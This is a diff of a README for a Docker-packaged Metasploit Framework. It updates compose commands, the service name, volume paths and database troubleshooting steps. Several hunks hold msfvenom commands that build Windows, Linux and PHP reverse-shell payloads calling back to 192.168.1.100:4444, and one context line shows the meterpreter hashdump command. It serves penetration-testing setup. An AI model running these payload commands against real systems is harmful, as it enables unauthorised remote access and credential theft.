@@ -15,7 +15,7 @@ Containerized Metasploit Framework providing a complete penetration testing envi
 
 ```bash
 # Pull and start Metasploit
-docker-compose up -d
+docker compose up -d
 ```
 
 ## Usage
@@ -24,20 +24,14 @@ docker-compose up -d
 
 ```bash
 # Interactive msfconsole
-docker-compose run --rm metasploit msfconsole
+docker compose run --rm ms ./msfconsole
 ```
 
 ### Run Specific Tools
 
 ```bash
 # msfvenom
-docker-compose run --rm metasploit msfvenom -p linux/x64/shell_reverse_tcp LHOST=<IP> LPORT=<PORT> -f elf > shell.elf
-
-# searchsploit
-docker-compose run --rm metasploit searchsploit apache
-
-# msfdb
-docker-compose run --rm metasploit msfdb init
+docker compose run --rm ms ./msfvenom -p linux/x64/shell_reverse_tcp LHOST=<IP> LPORT=<PORT> -f elf > shell.elf
 ```
 
 ## Features
@@ -98,18 +92,18 @@ msf6 > exploit
 
 ```bash
 # Windows reverse shell
-docker-compose run --rm metasploit \
-  msfvenom -p windows/meterpreter/reverse_tcp \
+docker compose run --rm ms \
+  ./msfvenom -p windows/meterpreter/reverse_tcp \
   LHOST=192.168.1.100 LPORT=4444 -f exe > shell.exe
 
 # Linux reverse shell
-docker-compose run --rm metasploit \
-  msfvenom -p linux/x64/shell_reverse_tcp \
+docker compose run --rm ms \
+  ./msfvenom -p linux/x64/shell_reverse_tcp \
   LHOST=192.168.1.100 LPORT=4444 -f elf > shell.elf
 
 # PHP reverse shell
-docker-compose run --rm metasploit \
-  msfvenom -p php/reverse_php \
+docker compose run --rm ms \
+  ./msfvenom -p php/reverse_php \
   LHOST=192.168.1.100 LPORT=4444 -f raw > shell.php
 ```
 
@@ -146,11 +140,11 @@ meterpreter > hashdump
 
 ```yaml
 services:
-  metasploit:
+  ms:
     image: metasploitframework/metasploit-framework:latest
     volumes:
-      - ./workspaces:/root/.msf4
-      - ./loot:/root/loot
+      - ./workspaces:/home/msf/.msf4
+      - ./loot:/home/msf/loot
     network_mode: host  # For reverse shells
     stdin_open: true
     tty: true
@@ -170,18 +164,18 @@ services:
 ### Database Connection Issues
 
 ```bash
-# Initialize database
-docker-compose run --rm metasploit msfdb init
+# The "db" service is the database: no "msfdb init" needed
+docker compose up -d db
 
 # Check database status
-docker-compose run --rm metasploit msfdb status
+docker compose run --rm ms ./msfconsole -q -x "db_status; exit"
 ```
 
 ### Module Not Found
 
 ```bash
 # Update Metasploit
-docker-compose pull
+docker compose pull
 
 # Reload modules
 msf6 > reload_all
